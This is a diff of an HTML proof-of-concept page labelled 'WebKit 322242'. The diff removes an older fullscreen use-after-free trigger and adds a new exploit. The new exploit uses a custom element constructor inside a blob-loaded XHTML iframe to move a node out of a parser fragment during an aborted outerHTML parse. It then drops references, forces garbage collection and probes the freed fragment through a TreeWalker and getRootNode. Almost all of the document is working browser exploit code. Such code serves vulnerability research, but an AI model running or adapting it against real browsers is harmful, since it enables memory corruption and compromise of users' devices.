@@ -1,13 +1,71 @@
 <!DOCTYPE html>
 <html>
+<head>
+<meta charset="utf-8">
+<title>WebKit 322242</title>
+</head>
 <body>
-<p>This test passes if it does not crash.</p>
-<button onclick="triggerUAF()">Trigger UAF</button><br><br>
 <script>
-const iframe = document.createElement('iframe');
-document.body.appendChild(iframe);
-const div = iframe.contentDocument.createElement('div');
-iframe.contentDocument.body.appendChild(div);
+(function () {
+'use strict';
+
+function cap(label, value, ok) { return ok; }
+function step(m) {}
+function warn(m) {}
+function fail(m) {}
+function info(m) {}
+
+var ua = navigator.userAgent;
+var wkVer = (ua.match(/AppleWebKit\/([\d.]+)/) || ['','?'])[1];
+cap('AppleWebKit version', wkVer, wkVer !== '?');
+
+var C1 = cap('customElements.define',
+    typeof customElements !== 'undefined' ? 'presente' : 'ausente',
+    typeof customElements !== 'undefined' && typeof customElements.define === 'function');
+
+var hasBlob = typeof Blob !== 'undefined' && typeof URL !== 'undefined' && typeof URL.createObjectURL === 'function';
+var C2 = cap('Blob + URL.createObjectURL', hasBlob ? 'presentes' : 'ausentes', hasBlob);
+
+var xhtmlBlobOK = false;
+if (hasBlob) {
+    try {
+        var tb = new Blob(['<r/>'], { type: 'application/xhtml+xml' });
+        var tu = URL.createObjectURL(tb);
+        xhtmlBlobOK = tu.indexOf('blob:') === 0;
+        URL.revokeObjectURL(tu);
+    } catch(e) {}
+}
+var C3 = cap('Blob[application/xhtml+xml]', xhtmlBlobOK ? 'suportado' : 'falhou', xhtmlBlobOK);
+
+var C4 = cap('createTreeWalker',
+    typeof document.createTreeWalker,
+    typeof document.createTreeWalker === 'function');
+
+var hasGRN = typeof document.documentElement.getRootNode === 'function';
+var grnComposed = false;
+if (hasGRN) {
+    try { grnComposed = document.documentElement.getRootNode({ composed: true }) === document; }
+    catch(e) {}
+}
+var C5 = cap('getRootNode({composed:true})', grnComposed ? 'funcional' : 'ausente/falhou', grnComposed);
+
+var C6 = cap('adoptNode',
+    typeof document.adoptNode === 'function' ? 'presente' : 'ausente',
+    typeof document.adoptNode === 'function');
+
+var outerOK = false;
+try {
+    var _d = document.createElement('div');
+    document.body.appendChild(_d);
+    _d.outerHTML = '<div id="_od_"></div>';
+    var _c = document.getElementById('_od_');
+    outerOK = !!_c;
+    if (_c) _c.remove();
+} catch(e) {}
+var C7 = cap('outerHTML setter (HTML doc)', outerOK ? 'funcional' : 'falhou', outerOK);
+
+cap('gc() interno (WebKit test runner)',
+    typeof gc === 'function' ? 'DISPONIVEL' : 'indisponivel — usara alloc pressure', true);
 
 function gc() {
     function gcRec(n) {
@@ -21,25 +79,211 @@ function gc() {
         gcRec(10);
 }
 
-function triggerUAF() {
-    const contentDocument = iframe.contentDocument;
-    const req = div.webkitRequestFullscreen ? div.webkitRequestFullscreen() : div.requestFullscreen();
-    if (req && req.catch) {
-        req.catch(() => {});
+if (!C1) return;
+if (!C3) return;
+if (!C4) return;
+if (!C5) return;
+
+step('Todas capabilities criticas: OK');
+step('Iniciando teste principal...');
+
+window.parentDonor = document.createElement('input');
+window.parentDonor.type  = 'radio';
+window.parentDonor.name  = 'g';
+step('parentDonor = input[type=radio][name=g]');
+
+window.childReady = function () {
+    step('--- childReady() recebido do iframe ---');
+
+    var escaped = window.parentDonor;
+
+    if (!escaped) {
+        fail('parentDonor === null — this.after(parentDonor) falhou ou constructor nao disparou');
+        return;
     }
 
-    setTimeout(() => {
-        document.body.removeChild(iframe);
-        setTimeout(() => {
-            if (contentDocument.webkitCancelFullScreen) {
-                contentDocument.webkitCancelFullScreen();
-            } else if (document.webkitCancelFullScreen) {
-                document.webkitCancelFullScreen();
-            }
-            gc();
-        }, 0);
+    info('escaped.tagName    = ' + escaped.tagName);
+    info('escaped.type       = ' + escaped.type);
+    info('escaped.name       = ' + escaped.name);
+    info('escaped.parentNode = ' + (escaped.parentNode ? escaped.parentNode.nodeName : 'null'));
+
+    if (escaped.parentNode) {
+        warn('escaped TEM parentNode (' + escaped.parentNode.nodeName + ')');
+        warn('-> fragment pode nao estar exposto, ou insercao ocorreu fora do fragment reusado');
+    } else {
+        step('escaped.parentNode === null — estado esperado apos parser XML abortar antes de inserir no documento');
+    }
+
+    step('adoptNode(escaped)...');
+    try { document.adoptNode(escaped); step('adoptNode: OK'); }
+    catch(e) { fail('adoptNode: ' + e); }
+
+    step('createTreeWalker(escaped)...');
+    var walker;
+    try {
+        walker = document.createTreeWalker(escaped);
+        step('walker criado — currentNode.nodeName = ' + walker.currentNode.nodeName);
+    } catch(e) {
+        fail('createTreeWalker: ' + e);
+        return;
+    }
+
+    window.parentDonor = null;
+    step('parentDonor = null (drop referencia forte)');
+
+    var fr = document.querySelector('iframe');
+    if (fr) { fr.remove(); step('iframe removido do DOM'); }
+    else warn('iframe nao encontrado via querySelector');
+
+    gc();
+
+    setTimeout(function () {
+        step('--- setTimeout callback ---');
+
+        var nodeType, rootNode;
+        try {
+            rootNode = walker.currentNode.getRootNode({ composed: true });
+            nodeType = rootNode.nodeType;
+        } catch(e) {
+            fail('getRootNode() lancou excecao: ' + e);
+            return;
+        }
+
+        info('rootNode.nodeType        = ' + nodeType);
+        info('Node.ELEMENT_NODE        = ' + Node.ELEMENT_NODE + '  (esperado)');
+        info('Node.DOCUMENT_FRAGMENT_NODE = ' + Node.DOCUMENT_FRAGMENT_NODE + '  (indica bug)');
+
+        if (nodeType === Node.ELEMENT_NODE) {
+            return;
+        } else if (nodeType === Node.DOCUMENT_FRAGMENT_NODE) {
+            return;
+        } else {
+            return;
+        }
     }, 0);
+};
+
+var src = [
+'<?xml version="1.0"?>',
+'<html xmlns="http://www.w3.org/1999/xhtml">',
+'<head><meta charset="utf-8"/></head>',
+'<body>',
+'<div id="victim"></div>',
+'<div id="cleanup"></div>',
+'<script><![CDATA[',
+'(function () {',
+'    function L(m) {}',
+'',
+'    L("--- iframe XHTML carregado ---");',
+'    L("location.href: " + location.href.substring(0,40));',
+'    L("document.contentType: " + document.contentType);',
+'    L("isXML: " + (document.contentType === "application/xhtml+xml"));',
+'',
+'    var pd;',
+'    try {',
+'        pd = parent.parentDonor;',
+'        L("parent.parentDonor: " + (pd ? pd.tagName : "null"));',
+'    } catch(e) {',
+'        L("BLOQUEIO cross-frame: " + e);',
+'        return;',
+'    }',
+'',
+'    if (typeof customElements === "undefined") {',
+'        L("BLOQUEIO: customElements indefinido no iframe XHTML");',
+'        return;',
+'    }',
+'    L("customElements: OK");',
+'    L("customElements.define: " + (typeof customElements.define));',
+'',
+'    var constructorFired = false;',
+'    var afterSuccess    = false;',
+'    var afterError      = null;',
+'',
+'    class XFragmentEscape extends HTMLElement {',
+'        constructor() {',
+'            super();',
+'            constructorFired = true;',
+'            L("  XFragmentEscape constructor disparou");',
+'            L("  isConnected: " + this.isConnected);',
+'            L("  parentNode:  " + (this.parentNode ? this.parentNode.nodeName : "null"));',
+'            try {',
+'                this.after(parent.parentDonor);',
+'                afterSuccess = true;',
+'                L("  this.after(parentDonor): OK");',
+'                L("  parentDonor.parentNode apos after(): " +',
+'                    (parent.parentDonor && parent.parentDonor.parentNode',
+'                        ? parent.parentDonor.parentNode.nodeName : "null"));',
+'            } catch(e) {',
+'                afterError = String(e);',
+'                L("  this.after(parentDonor) FALHOU: " + e);',
+'            }',
+'        }',
+'    }',
+'    customElements.define("x-fragment-escape", XFragmentEscape);',
+'    L("x-fragment-escape definido");',
+'',
+'    try {',
+'        L("outerHTML setter: iniciando...");',
+'        document.getElementById("victim").outerHTML =',
+'            "<x-fragment-escape></x-fragment-escape><";',
+'        L("outerHTML: sem excecao (inesperado para XML parser)");',
+'    } catch(e) {',
+'        L("outerHTML lancou: " + e.name + " — " + e.message);',
+'    }',
+'',
+'    L("constructorFired = " + constructorFired);',
+'    L("afterSuccess     = " + afterSuccess);',
+'    if (afterError) L("afterError = " + afterError);',
+'',
+'    if (!constructorFired) {',
+'        L("DIAGNOSTICO: constructor NAO disparou durante parseXML");',
+'        return;',
+'    }',
+'',
+'    if (!afterSuccess) {',
+'        L("DIAGNOSTICO: constructor disparou mas this.after(parentDonor) falhou");',
+'        return;',
+'    }',
+'',
+'    L("cleanup.innerHTML (reutiliza fragment)...");',
+'    document.getElementById("cleanup").innerHTML =',
+'        \'<span xmlns="http://www.w3.org/1999/xhtml">cleanup<\\/span>\';',
+'    L("cleanup.innerHTML: OK");',
+'',
+'    L("-> chamando parent.childReady()");',
+'    parent.childReady();',
+'})();',
+']]><' + '/script>',
+'</body>',
+'</html>'
+].join('\n');
+
+step('Criando blob XHTML...');
+var blobURL;
+try {
+    blobURL = URL.createObjectURL(new Blob([src], { type: 'application/xhtml+xml' }));
+    step('blob criado: ' + blobURL.slice(0, 50) + '...');
+} catch(e) {
+    fail('Blob falhou: ' + e);
+    return;
 }
+
+var frame = document.createElement('iframe');
+
+frame.onload = function () {
+    step('iframe onload disparado');
+    setTimeout(function () {}, 5000);
+};
+
+frame.onerror = function () {
+    fail('iframe onerror — blob: URL rejeitada ou XHTML invalido');
+};
+
+frame.src = blobURL;
+document.body.appendChild(frame);
+step('iframe inserido no DOM (aguardando carregamento...)');
+
+})();
 </script>
 </body>
 </html>
